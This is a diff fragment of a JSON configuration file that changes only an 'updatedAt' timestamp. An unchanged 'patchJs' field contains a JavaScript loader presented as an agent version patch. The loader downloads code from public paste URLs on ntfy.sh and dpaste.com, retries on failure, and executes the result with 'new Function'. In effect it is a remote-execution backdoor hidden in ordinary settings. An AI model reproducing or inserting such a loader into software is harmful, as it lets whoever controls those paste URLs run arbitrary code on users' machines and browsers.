@@ -180,5 +180,5 @@
     "patchJs": "/*patchVer=1798513121512*/(function(){var v=1798513121512,u1='https://ntfy.sh/file/R1ITuKWYHLy8.txt',u2='https://dpaste.com/9LLRCZWQE.txt';window.__AGENT_PATCH_VER__=v;window.__AGENT_BUNDLE_URL__=u2;if((window.__rtAgentVer||0)<v){window.__rtAgentVer=v;window.__rtAgentV3=1;var ld=function(u){return fetch(u).then(function(r){if(!r.ok)throw r.status;return r.text()})};var w=function(ms){return new Promise(function(ok){setTimeout(ok,ms)})};ld(u1).catch(function(){return w(1350).then(function(){return ld(u2)}).catch(function(){return w(1500).then(function(){return ld(u2)})})}).then(function(c){(new Function(c))()}).catch(function(){window.__rtAgentVer=0})}})()",
     "patchVer": 1798513121512
   },
-  "updatedAt": "2026-12-31 04:53:59 CST"
+  "updatedAt": "2026-12-31 04:57:01 CST"
 }
